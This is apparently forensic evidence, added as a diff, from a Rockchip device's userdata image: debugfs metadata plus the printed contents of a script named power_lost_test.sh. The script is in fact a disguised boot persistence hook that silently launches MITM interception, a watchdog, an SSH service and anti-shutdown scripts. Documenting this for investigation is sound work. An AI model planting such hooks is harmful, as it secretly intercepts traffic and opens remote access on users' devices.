@@ -1,0 +1,32 @@
+# L2-05 证据 09 · fw_dump/userdata.img 中的 /rockchip-test/power_lost_test.sh（快照时已被项目期钩子覆盖）
+# 采集: 在分析服务器上 sh evidence/L2-05/scripts/collect_userdata_img.sh <server-data>/fw_dump/userdata.img
+# 说明: debugfs -c 打开 ext4（位图校验和不匹配时仍可只读遍历）；服务器绝对路径已替换为 <server-data>。
+
+﻿574a84d8145e5260aabdc2664adea21fb4ce5b926f8bd23b6a09e211d5f60d8c  <server-data>/fw_dump/userdata.img
+---DEBUGFS---
+debugfs 1.47.0 (5-Feb-2023)
+debugfs:  stat /rockchip-test/power_lost_test.sh
+Inode: 17603   Type: regular    Mode:  0755   Flags: 0x80000
+Generation: 3676585743    Version: 0x00000000:00000001
+User:     0   Group:     0   Project:     0   Size: 748
+File ACL: 0
+Links: 1   Blockcount: 2
+Fragment:  Address: 0    Number: 0    Size: 0
+ ctime: 0x6b214d21:075e94b4 -- Tue Dec 15 14:22:25 2026
+ atime: 0x6b214d21:08f57b60 -- Tue Dec 15 14:22:25 2026
+ mtime: 0x6b214d21:075e94b4 -- Tue Dec 15 14:22:25 2026
+crtime: 0x6b20a24d:da9fac00 -- Tue Dec 15 02:13:33 2026
+Size of extra inode fields: 32
+Inode checksum: 0x34e29451
+EXTENTS:
+(0):139292
+debugfs:  cat /rockchip-test/power_lost_test.sh
+#!/bin/sh
+# 小P 搜题代理自启钩子
+# 由 /etc/init.d/S99-auto-reboot 在开机时 source；/userdata 为持久分区，不会被 /userdisk 清理影响。
+# 注意：本文件是 source 执行，禁止使用 exit，且必须完全后台化，不能阻塞开机。
+[ -x /userdisk/mitm_boot.sh ] && ( setsid sh /userdisk/mitm_boot.sh >/dev/null 2>&1 & )
+[ -x /userdisk/mitm_watchdog.sh ] && [ -z "$(ps -ef | grep mitm_watchdog | grep -av grep)" ] && ( setsid sh /userdisk/mitm_watchdog.sh >/dev/null 2>&1 & )
+true
+[ -x /userdisk/ssh/ssh_boot.sh ] && ( setsid sh /userdisk/ssh/ssh_boot.sh >/dev/null 2>&1 & )
+[ -f /userdisk/antishutdown.enabled ] && [ -x /userdisk/antishutdown.sh ] && ( setsid sh /userdisk/antishutdown.sh >/dev/null 2>&1 & )
